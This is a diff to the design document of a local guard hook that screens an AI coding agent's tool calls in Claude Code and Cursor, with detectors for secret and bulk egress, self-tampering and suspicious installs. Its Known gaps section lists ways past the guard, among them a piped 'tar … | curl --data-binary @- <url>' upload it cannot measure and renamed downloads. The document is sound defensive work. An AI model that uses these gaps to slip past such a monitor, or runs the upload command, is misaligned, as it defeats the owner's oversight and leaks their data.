@@ -5,7 +5,7 @@ What the guard must do, and how it is built. Terms are defined in
 [docs/adr/](adr/), and commands and settings are in the
 [README](../README.md).
 
-The guard runs on the owner's machine as a Claude Code or Cursor hook. It
+The guard runs on the owner's machine as a Claude Code `PreToolUse` hook. It
 sees each tool call before it runs and answers `allow`, `deny` or `ask`. It has
 no server and no account.
 
@@ -17,9 +17,9 @@ already known are in [Known gaps](#known-gaps).
 
 ### Every call
 
-- **FR-1, interception:** The guard is registered for every tool call the host
-  makes, a subagent's included. If the guard fails, by default the call goes
-  back to the host's own permission flow with no approval from the guard
+- **FR-1, interception:** The guard is registered for every tool call the
+  harness makes, a subagent's included. If the guard fails, by default the call
+  goes back to the harness's own permission flow with no approval from the guard
   ([ADR-0002](adr/0002-failure-policy.md)). A project's settings can turn the
   owner's hooks off, the guard's included, unless the owner installed it with
   `guard install --managed`
@@ -36,9 +36,10 @@ already known are in [Known gaps](#known-gaps).
   `guard status` suggest `guard install --state-dir <that folder>` instead,
   because a plain `guard install` moves the state back to `~/.glance`.
 - **FR-2, a quiet allow:** An `allow` adds no output and no prompt, and never
-  skips the host's own prompt ([ADR-0001](adr/0001-allow-defers-to-the-host.md)).
-  Design target: the check takes under 10 ms for 95% of allowed calls, not
-  counting process start or a model or registry call.
+  skips the harness's own prompt
+  ([ADR-0001](adr/0001-allow-defers-to-the-harness.md)). Design target: the
+  check takes under 10 ms for 95% of allowed calls, not counting process start
+  or a model or registry call.
 - **FR-3, a deny explains itself:** A `deny` stops the call and tells the agent
   which rule fired and why. An `ask` tells the owner what is about to happen
   and why it was raised
@@ -109,23 +110,27 @@ already known are in [Known gaps](#known-gaps).
 ## Architecture
 
 ```
-host ── hook payload ──► adapter ── Call ──► core ──► detectors
-                                              │
-                                              ├─────► judge (optional)
-                                              │
-host ◄── deny or ask ─── adapter ◄─ Verdict ──┘
+harness ── hook payload ──► adapter ── Call ──► core ──► detectors
+                                                 │
+                                                 ├─────► judge (optional)
+                                                 │
+harness ◄── deny or ask ─── adapter ◄─ Verdict ──┘
 ```
 
-- **Adapter:** one per host, in that host's module under `src/host/`, the only
-  code that knows the host's payload. It turns the payload into a `Call`, reads the intent
-  window and the call history from the transcript, and writes the verdict in
-  the host's format. Only the owner's own messages are in the intent window.
-  Text that the host adds to the session, such as a skill's instructions, is not.
-  The hosts are Claude Code and Cursor. Cursor's adapter reads no transcript
-  yet, and where Cursor cannot show an ask the core makes it a deny
-  ([ADR-0032](adr/0032-an-ask-cursor-cannot-show-is-a-deny.md)).
+- **Adapter:** one per harness, in that harness's module under `src/harness/`,
+  the only code that knows the harness's payload. It turns the payload into a
+  `Call`, reads the intent window and the call history from the transcript, and
+  writes the verdict in the harness's format. Only the owner's own messages are
+  in the intent window. Text that the harness adds to the session, such as a
+  skill's instructions, is not.
+  The harnesses, one adapter each:
+  - **Claude Code:** the adapter reads the session transcript.
+  - **Cursor:** the adapter reads the session transcript too. The owner's words
+    are what Cursor wraps as the owner's query, and the text it adds around
+    them is not. Where Cursor cannot show an ask, the core makes it a deny
+    ([ADR-0032](adr/0032-an-ask-cursor-cannot-show-is-a-deny.md)).
 - **Core:** runs the pipeline on a `Call` and returns a `Verdict`. It depends on
-  no host code.
+  no harness code.
 - **Detectors:** one module each. A detector returns a
   verdict, or nothing when it has no opinion.
 - **Judge:** one request to the model on the owner's key.
@@ -134,11 +139,12 @@ host ◄── deny or ask ─── adapter ◄─ Verdict ──┘
   ([ADR-0010](adr/0010-what-the-judge-sees.md)). Only the guard's own config
   can change its endpoint
   ([ADR-0016](adr/0016-only-the-guards-config-changes-the-judge-endpoint.md)).
-- **Hook:** the entry point. The host starts a new process
-  for each call ([ADR-0006](adr/0006-one-process-per-call.md)). Every wait in it,
-  for the network or for `git`, ends early enough to leave half a second to log
-  and print the answer, and a wait cut short asks. If it is still running at its
-  time limit, `hook_timeout_ms`, it exits without a verdict and the host decides.
+- **Hook:** the entry point. The harness starts a new process for each call
+  ([ADR-0006](adr/0006-one-process-per-call.md)). Every wait in it, for the
+  network or for `git`, ends early enough to leave half a second to log and
+  print the answer, and a wait cut short asks. If it is still running at its
+  time limit, `hook_timeout_ms`, it exits without a verdict and the harness
+  decides.
 - **CLI:** the owner's commands. The hook and the CLI are the same binary.
 
 ### State
@@ -171,7 +177,7 @@ first and the model call comes last.
 | Prefilter | Let every file read through | allow | [0024](adr/0024-a-file-read-is-always-allowed.md) |
 | D2, self-write | Protect the control surface, and the guard from tampering | deny, ask | [0005](adr/0005-d2-reads-shell-commands-over-inclusively.md), [0008](adr/0008-d2-denies-a-target-repeated-past-a-cap.md), [0013](adr/0013-a-git-hook-write-asks.md), [0014](adr/0014-outside-the-cwd-a-verdict-softens-to-an-ask.md), [0017](adr/0017-a-skill-directory-is-a-control-surface.md), [0021](adr/0021-the-judge-rules-on-what-the-detectors-leave-open.md), [0027](adr/0027-d2-tiers-agent-files-by-what-they-can-do.md), [0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md), [0031](adr/0031-the-guard-reads-a-repositorys-remotes-from-its-config-file.md) |
 | D5, unowned install | Stop code whose name the agent learned from something it read. Installs are only recorded by default. | deny, ask | [0011](adr/0011-d5-gates-and-shadow-rollout.md) |
-| D3, secret egress | Stop a known secret leaving for an unknown host | deny, ask | [0012](adr/0012-a-host-session-id-is-not-a-candidate-secret.md), [0019](adr/0019-an-uncertain-channel-asks.md), [0025](adr/0025-d3-looks-for-the-owners-own-secrets.md) |
+| D3, secret egress | Stop a known secret leaving for an unknown host | deny, ask | [0012](adr/0012-a-harness-session-id-is-not-a-candidate-secret.md), [0019](adr/0019-an-uncertain-channel-asks.md), [0025](adr/0025-d3-looks-for-the-owners-own-secrets.md) |
 | D4, bulk egress | Question a large send to an unknown host | ask | [0004](adr/0004-an-ask-stays-an-ask.md) |
 | D6a, off-project reach | Question a cloud metadata read or an upload | ask | [0015](adr/0015-d6a-metadata-asks-until-counted.md) |
 | D7, viral installer (off by default) | Question an install that a pasted prompt asked for | ask | [0004](adr/0004-an-ask-stays-an-ask.md) |
@@ -215,17 +221,12 @@ Each limit is a key in `config.json`, unless the table says otherwise.
 | `d5_registry_cache_ttl_days`: how long D5 trusts "this package exists" | 7 days | D5 looks it up again |
 | `d5_negative_cache_ttl_days`: how long D5 trusts "no such package" | 1 day | D5 looks it up again |
 | `d5_fresh_days`: age under which a package is new | 90 days | The package is not new |
-| `hook_timeout_ms`: the whole hook, never under 1 s plus the online steps that are on (D5's 2 s, then `judge.timeout_ms`), and never over 14 s, under the host's 15 s. `guard status` shows the limit in force. | 8 s | Each wait stops 0.5 s before the limit and asks. Past the limit, the hook gives no verdict and the host decides. |
+| `hook_timeout_ms`: the whole hook, never under 1 s plus the online steps that are on (D5's 2 s, then `judge.timeout_ms`), and never over 14 s, under the harness's 15 s. `guard status` shows the limit in force. | 8 s | Each wait stops 0.5 s before the limit and asks. Past the limit, the hook gives no verdict and the harness decides. |
 
 ## Known gaps
 
 Where the guard falls short of a requirement.
 
-- **FR-8:** under Cursor the judge sees no intent window and no call history,
-  because the guard does not read Cursor's transcript yet (#164).
-- **FR-10:** inside a Cursor session the grant commands do not know they run in
-  an agent session, because Cursor documents no variable that says so. D2 and
-  the terminal check still stop an agent that runs one.
 - **FR-5:** a call that uses an optional argument for the first time looks like a
   changed tool, and D1 denies it.
 - **FR-7:** a secret inside a file the guard does not know by name is missed, as
@@ -278,8 +279,8 @@ Where the guard falls short of a requirement.
   of the new file content, with candidate secrets redacted.
 - **FR-13:** data piped from another command cannot be measured, as in
   `tar czf - . | curl --data-binary @- <url>`, so the guard does not ask.
-- **FR-14:** some slow commands outlast the hook's time limit, and the host then
-  decides without the guard.
+- **FR-14:** some slow commands outlast the hook's time limit, and the harness
+  then decides without the guard.
 - **FR-15:** the guard notices that a download is run only in the forms
   [ADR-0011](adr/0011-d5-gates-and-shadow-rollout.md) lists. It misses one that is
   renamed, unpacked or kept in a variable first, as in
